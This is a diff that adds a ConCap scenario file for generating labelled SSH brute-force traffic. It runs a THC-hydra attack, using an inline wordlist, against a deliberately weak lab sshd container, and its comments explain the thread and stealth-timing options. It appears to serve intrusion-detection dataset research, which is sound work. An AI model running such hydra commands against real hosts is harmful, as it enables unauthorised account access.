@@ -1,0 +1,59 @@
+type: single-target
+# SSH brute-force with THC-hydra (vanhauser/hydra is Alpine-based and ships hydra with the ssh
+# module built in, so no runtime package install is needed -- contrast with patator-ssh.yaml which
+# has to `apk add py3-paramiko`). The tiny inline wordlist ends with the target's real password
+# ("root"). `-f` makes hydra stop the moment it finds a valid login and exit 0 -> ConCap marks the
+# scenario successful and runs flow extraction (no `partial-` artifacts). `-t 4` caps parallel
+# connections so the flows stay clean/reproducible.
+attacker:
+  name: hydra
+  image: vanhauser/hydra:latest
+  #-f exits once it gets a valid login
+  #-t 4 sets 4 threads maximum
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    hydra -l root -P /tmp/wl.txt -f -t 4 -o /tmp/hydra.out ssh://$TARGET_IP:22
+  # atkTime omitted on purpose: the command self-terminates (`-f` on success, or the short wordlist
+  # is exhausted) and exits 0. With a LARGE wordlist add e.g. `atkTime: 300s` -- but ConCap prepends
+  # `timeout <atkTime>` which only binds the FIRST command in the `&&` chain; to hard-cap the brute
+  # force itself, wrap the whole command in `sh -c "..."`.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   Concurrency / threads: `-t N` = parallel connects per target (default 16; we use 4). `-T N` =
+  #     parallel connects overall when attacking a host list with `-M`.
+  #   Fully sequential (one attempt at a time): `-t 1`.
+  #   Inter-attempt delay / timing (stealth): `-W SECONDS` = wait between connects per thread (default
+  #     0); `-c SECONDS` = wait per login attempt across ALL threads (this one forces `-t 1`, the
+  #     strongest rate-limit); `-w SECONDS` = response timeout (default 32).
+  #   Connection reuse / persistence: hydra opens a FRESH TCP connection per guess -- there is no
+  #     connection-reuse knob, so the only way to shrink the flow count is to lower `-t`.
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-hydra"
